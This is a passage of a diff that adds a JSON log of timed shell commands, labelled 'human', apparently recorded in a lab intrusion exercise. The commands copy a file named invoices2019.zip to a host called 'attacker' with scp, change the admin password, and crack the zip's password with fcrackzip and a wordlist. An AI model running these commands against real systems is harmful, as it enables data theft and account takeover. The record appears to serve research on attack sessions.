+   "t_enter": 5535.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 150,
+   "text": "cd",
+   "t_start": 5548.0,
+   "t_enter": 5548.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 151,
+   "text": "scp /home/admin/invoices2019.zip admin@server:/root/desktop",
+   "t_start": 5550.0,
+   "t_enter": 5550.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 152,
+   "text": "scp /home/admin/invoices2019.zip root@attacker:/root/desktop",
+   "t_start": 5562.0,
+   "t_enter": 5562.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 153,
+   "text": "scp /home/admin/invoices2019.zip root@attacker/root/desktop",
+   "t_start": 5573.0,
+   "t_enter": 5573.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 154,
+   "text": "scp /home/admin/invoices2019.zip root@attacker /root/desktop",
+   "t_start": 5578.0,
+   "t_enter": 5578.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 155,
+   "text": "scp /home/admin/invoices2019.zip root@attacker:/root/desktop",
+   "t_start": 5582.0,
+   "t_enter": 5582.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 156,
+   "text": "passwd admin",
+   "t_start": 5692.0,
+   "t_enter": 5692.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 157,
+   "text": "clear",
+   "t_start": 5735.0,
+   "t_enter": 5735.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 158,
+   "text": "passwd admin",
+   "t_start": 5739.0,
+   "t_enter": 5739.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 159,
+   "text": "clear",
+   "t_start": 5763.0,
+   "t_enter": 5763.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 160,
+   "text": "passwd admin",
+   "t_start": 5767.0,
+   "t_enter": 5767.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 161,
+   "text": "ssh admin@10.1.26.9",
+   "t_start": 6022.0,
+   "t_enter": 6022.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 162,
+   "text": "ls",
+   "t_start": 6032.0,
+   "t_enter": 6032.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 163,
+   "text": "scp admin@10.1.26.9:/invoices2019.zip /home",
+   "t_start": 6230.0,
+   "t_enter": 6230.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 164,
+   "text": "scp admin@10.1.26.9:invoices2019.zip /home",
+   "t_start": 6241.0,
+   "t_enter": 6241.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 165,
+   "text": "scp admin@server:invoices2019.zip /home",
+   "t_start": 6292.0,
+   "t_enter": 6292.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 166,
+   "text": "scp admin@10.1.26.9:invoices2019.zip /desktop",
+   "t_start": 6321.0,
+   "t_enter": 6321.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 167,
+   "text": "scp admin@10.1.26.9:invoices2019.zip /root/home",
+   "t_start": 6378.0,
+   "t_enter": 6378.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 168,
+   "text": "cd root",
+   "t_start": 6473.0,
+   "t_enter": 6473.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 169,
+   "text": "cd /root/",
+   "t_start": 6480.0,
+   "t_enter": 6480.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 170,
+   "text": "ls",
+   "t_start": 6481.0,
+   "t_enter": 6481.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 171,
+   "text": "fcrackzip -u -D -p /usr/share/wordlists/fasttrack.txt home.zip",
+   "t_start": 6522.0,
+   "t_enter": 6522.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 172,
+   "text": "fcrackzip -u -D -p /usr/share/wordlists/fasttrack.txt invoices2019.zip",
+   "t_start": 6540.0,
+   "t_enter": 6540.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 173,
+   "text": "fcrackzip -u -D -p /usr/share/wordlists/fasttrack.txt home",
+   "t_start": 6612.0,
+   "t_enter": 6612.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 174,
+   "text": "cd Desktop",
+   "t_start": 6622.0,
+   "t_enter": 6622.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 175,
+   "text": "fcrackzip -u -D -p /usr/share/wordlists/fasttrack.txt home",
+   "t_start": 6625.0,
+   "t_enter": 6625.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 176,
+   "text": "clear",
+   "t_start": 6636.0,
+   "t_enter": 6636.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 177,
+   "text": "fcrackzip -u -D -p /usr/share/wordlists/fasttrack.txt home",
+   "t_start": 6638.0,
+   "t_enter": 6638.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 178,
+   "text": "cd ..",
+   "t_start": 6739.0,
+   "t_enter": 6739.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 179,
+   "text": "/usr/share/",
+   "t_start": 6761.0,
+   "t_enter": 6761.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 180,
+   "text": "locate wordlists",
+   "t_start": 6786.0,
+   "t_enter": 6786.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 181,
+   "text": "cd /usr/",
+   "t_start": 6799.0,
+   "t_enter": 6799.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 182,
+   "text": "ls",
+   "t_start": 6801.0,
+   "t_enter": 6801.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 183,
+   "text": "cd /share",
+   "t_start": 6816.0,
+   "t_enter": 6816.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 184,
+   "text": "cd /shafre",
+   "t_start": 6832.0,
+   "t_enter": 6832.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 185,
+   "text": "cd",
+   "t_start": 6838.0,
+   "t_enter": 6838.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 186,
+   "text": "cd /usr/share/wordlists/",
+   "t_start": 6852.0,
+   "t_enter": 6852.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 187,
+   "text": "ls",
+   "t_start": 6855.0,
+   "t_enter": 6855.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
